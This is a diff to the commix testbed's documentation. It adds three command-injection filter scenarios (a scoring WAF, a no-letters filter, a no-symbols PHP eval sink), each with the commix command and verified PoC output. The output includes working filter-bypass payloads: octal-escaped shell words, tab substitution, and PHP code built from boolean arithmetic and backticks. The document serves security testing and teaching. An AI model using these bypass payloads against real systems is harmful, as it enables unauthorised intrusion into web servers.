@@ -12,6 +12,14 @@ Using this testbed, researchers and security professionals can reliably reproduc
 
 These scenarios help demonstrate how Commix's payload crafting, tampering techniques, and options can successfully bypass filters.
 
+> [!NOTE]
+> Every scenario below names the tamper script that answers its filter, which is what makes it clear
+> *why* the filter falls. The whitespace ones do not have to be named to be found: where nothing is
+> confirmed with a plain whitespace, commix asks whether to go around it and reaches for `space2ifs`
+> itself (then `space2htab`, where `$` turns out to be filtered along with it), so those scenarios
+> are confirmed without `--tamper` once the question is answered. Naming the script, as these
+> examples do, skips the question and pins the payload to that one substitute from the start.
+
 | #  | Scenario                                                                 | Blocking Mechanism Summary                                      |
 |----|--------------------------------------------------------------------------|------------------------------------------------------------------|
 | 1  | [lax_domain_name.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/lax_domain_name.php) | Allows only letters, digits, hyphens, and dots, rejecting shell characters |
@@ -28,6 +36,9 @@ These scenarios help demonstrate how Commix's payload crafting, tampering techni
 | 12 | [multiple_os_commands_blacklisting.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/multiple_os_commands_blacklisting.php) | Detects and blocks known command names often used in exploits |
 | 13 | [no_dash.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/no_dash.php) | Rejects a bare hyphen, meant to stop flag injection - every separator and substitution syntax still passes |
 | 14 | [command_name_blacklist.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/command_name_blacklist.php) | Blocks a list of command names as whole words, run through the target's default (non-`bash`) shell |
+| 15 | [waf_phpids.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/waf_phpids.php) | A converged WAF, in the spirit of DVWA's bundled PHPIDS, scores several weak signatures and blocks once their sum crosses a threshold |
+| 16 | [no_letters.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/no_letters.php) | Rejects any ASCII letter outright, leaving digits, separators and quoting untouched |
+| 17 | [no_symbols_eval.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/no_symbols_eval.php) | Rejects a quote, a digit, `_`, `$`, `;` and a space all at once, against a PHP `eval()` sink |
 
 
 ## Contents
@@ -46,6 +57,9 @@ These scenarios help demonstrate how Commix's payload crafting, tampering techni
 - [12. multiple_os_commands_blacklisting.php](#12-multiple_os_commands_blacklistingphp)
 - [13. no_dash.php](#13-no_dashphp)
 - [14. command_name_blacklist.php](#14-command_name_blacklistphp)
+- [15. waf_phpids.php](#15-waf_phpidsphp)
+- [16. no_letters.php](#16-no_lettersphp)
+- [17. no_symbols_eval.php](#17-no_symbols_evalphp)
 
 ---
 
@@ -595,6 +609,83 @@ Parameter: addr (POST)
  * Technique: File-based
  * Type: Blind command injection
  * Payload: $(printf '\102\121\115');$(printf '\145\143\150\157') $(printf '\120\111\102\107\120\130') >$(printf '\057\166\141\162\057\167\167\167\057\150\164\155\154\057\120\111\102\107\120\130\056\164\170\164');
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell type: 'POSIX'
+```
+
+---
+
+#### 15. [waf_phpids.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/waf_phpids.php)  
+A converged filter sits in front of the page itself, the way DVWA's own bundled PHPIDS integration scores a request rather than matching it against one rule - its own 403 and no app output at all once several independent signatures (a literal space, `${IFS}`, a bare shell metacharacter, `$(...)`, a bare hyphen, the word `sleep`) add up past a threshold. A space or `${IFS}` alone already crosses it; nothing else here does on its own, nor in combination. commix detects the block on the plain, untampered request, applies its first WAF-evasion tier automatically, and - finding that one still blocked, since its `space2ifs` substitution carries `${IFS}` right past the same signature it was meant to dodge - escalates on its own to the next tier, whose `space2htab` reaches a tab instead and needs no signature here to answer for.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/filters/waf_phpids.php" --data="addr=127.0.0.1" --os-cmd="id"
+```
+
+**PoC (verified against commix-testbed, no options beyond the target needed):**
+
+```text
+[info] Checking whether some kind of WAF/IPS is protecting the target.
+[warning] It seems some kind of WAF/IPS is protecting the target.
+[warning] Still being blocked, so stepping the evasion up to the 'rev', 'randomcase', 'xforwardedfor', 'dollaratsigns', 'space2htab' tamper scripts.
+[info] POST parameter 'addr' appears to be injectable via results-based classic command injection technique.
+[info] Bypassed the WAF/IPS by using the 'rev', 'randomcase', 'xforwardedfor', 'dollaratsigns', 'space2htab' tamper scripts.
+```
+
+---
+
+#### 16. [no_letters.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/no_letters.php)  
+A blind sink rejects the value outright if it contains a single ASCII letter, upper or lower case - every digit, separator and quoting character still passes through untouched, and `exec()` runs the command through `bash` rather than the target's own default shell. ANSI-C quoting spells a word out as `$'\NNN\NNN...'`, one octal escape per character, nothing but digits and a backslash - `ansiquoteoctal` reaches it directly. Against a stricter POSIX shell without this quoting (e.g. `dash`), the only letter-free primitive left is filename globbing - `?` matching any one character, resolved by the shell itself against `/bin` - which `noletters` falls back to, though it only lands where no other file in `/bin` shares the glob's length, and gives up outright wherever one does.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/filters/no_letters.php" --data="addr=127.0.0.1" --tamper="ansiquoteoctal"
+```
+
+**PoC (verified against commix-testbed):**
+
+```text
+Identified the following injection point(s) with a total of 65 HTTP(S) requests:
+Parameter: addr (POST)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: $'\170';$'\145\143\150\157' $'\104\123\121\130\105\114'$((72+83))$($'\145\143\150\157' $'\104\123\121\130\105\114')$'\104\123\121\130\105\114';
+
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: $'\170';$'\145\143\150\157' $'\101\103\131\126\112\110' >$'\057\166\141\162\057\167\167\167\057\150\164\155\154\057\101\103\131\126\112\110\056\164\170\164';
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell type: 'POSIX'
+```
+
+---
+
+#### 17. [no_symbols_eval.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/no_symbols_eval.php)  
+A PHP `eval()` sink rejects the value if it contains a quote of either kind, a digit, an underscore, a dollar sign, a semicolon or a space - six characters blocked at once, ruling out a literal number, a variable reference, a string and the usual way of ending one statement and starting the next, all in a single rule. None of the six is actually needed to run PHP code: a closing `?>` tag ends a statement exactly as `;` would; a literal integer is `true` added to itself that many times, a boolean the moment arithmetic touches it; and an empty string is the keyword `NULL`, read back as the same nothing once `.` concatenation touches it. `phpnosymbols` rewrites a payload for exactly these three symbols, paired with `space2htab` for the filtered space and `--skip-calc` since the decision payload's own arithmetic probe would otherwise still carry a `$` inside the shell command it runs.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/filters/no_symbols_eval.php" --data="addr=x" --eval=php --tamper="phpnosymbols,space2htab" --skip-calc
+```
+
+**PoC (verified against commix-testbed, all four techniques confirmed):**
+
+```text
+Identified the following injection point(s) with a total of 320 HTTP(S) requests:
+Parameter: addr (POST)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: x.print(`echo	FYIJAB`.`echo	FYIJAB`.`echo	FYIJAB`)?>
+
+ * Technique: Boolean-based
+ * Type: Blind code injection
+ * Payload: x.((strlen(rtrim(`echo	XNWRWN`))==(true+true+true+true+true+true))?NULL:exit())?>
+
+ * Technique: Time-based
+ * Type: Blind code injection
+ * Payload: x.sleep((true+true+true+true+true)*((true+true+true+true+true+true)==strlen(rtrim(`echo	WYLWFQ`))))?>
+
+ * Technique: File-based
+ * Type: Blind code injection
+ * Payload: JVM.`echo	IPDTCV	>/tmp/KQAVMT.txt`.((strlen(rtrim(`cat	/tmp/KQAVMT.txt`))==(true+true+true+true+true+true))?NULL:exit())?>
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell type: 'POSIX'
 ```
